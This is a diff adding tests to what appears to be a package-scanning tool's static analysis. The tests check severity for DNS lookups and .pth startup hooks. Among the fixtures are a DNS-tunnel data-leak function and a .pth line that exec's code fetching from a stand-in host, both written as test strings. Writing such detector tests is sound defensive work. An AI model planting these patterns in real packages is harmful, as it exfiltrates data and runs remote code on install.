@@ -41,3 +41,36 @@ def test_build_meta_picks_source_repo():
     m = build_meta(proj, rel, "26.1.0")
     assert m.repository == "https://github.com/python-attrs/attrs"
     assert m.homepage == "https://www.attrs.org"
+
+
+def test_dns_lookup_of_a_parameter_is_normal():
+    lib = "import socket\ndef connect(host, port):\n    return socket.getaddrinfo(host, port)\n"
+    assert "NET-DNS" not in rules_of(lib, "import")
+    tunnel = "import socket\ndef leak(data):\n    socket.gethostbyname(f'{data}.x.invalid')\n"
+    assert "NET-DNS" in rules_of(tunnel, "import")
+
+
+def _wheel(files: dict[str, str]):
+    from vigil.registry.archive import VFS
+    vfs = VFS()
+    for k, v in files.items():
+        vfs.files[f"wheel/{k}"] = v.encode()
+    vfs.total_size = sum(len(b) for b in vfs.files.values())
+    return vfs
+
+
+def _pth_severity(line: str) -> str:
+    from vigil.analysis.static.engine import analyze_package
+    res = analyze_package(_wheel({"x.pth": line + "\n", "x_pkg/__init__.py": ""}), "pypi")
+    return next(f.severity.value for f in res.findings if f.rule == "HOOK-PTH")
+
+
+def test_coverage_style_pth_is_low():
+    cov = ("import sys; exec('import os\\n\\nif os.getenv(\"COVERAGE_PROCESS_START\"):\\n try:\\n  import coverage\\n"
+           "  coverage.process_startup()\\n except Exception:\\n  pass\\n')")
+    assert _pth_severity(cov) == "low"
+
+
+def test_pth_exec_of_network_code_stays_high():
+    bad = "import sys; exec('import urllib.request as u; u.urlopen(\"https://x.invalid/p\").read()')"
+    assert _pth_severity(bad) in ("high", "critical")
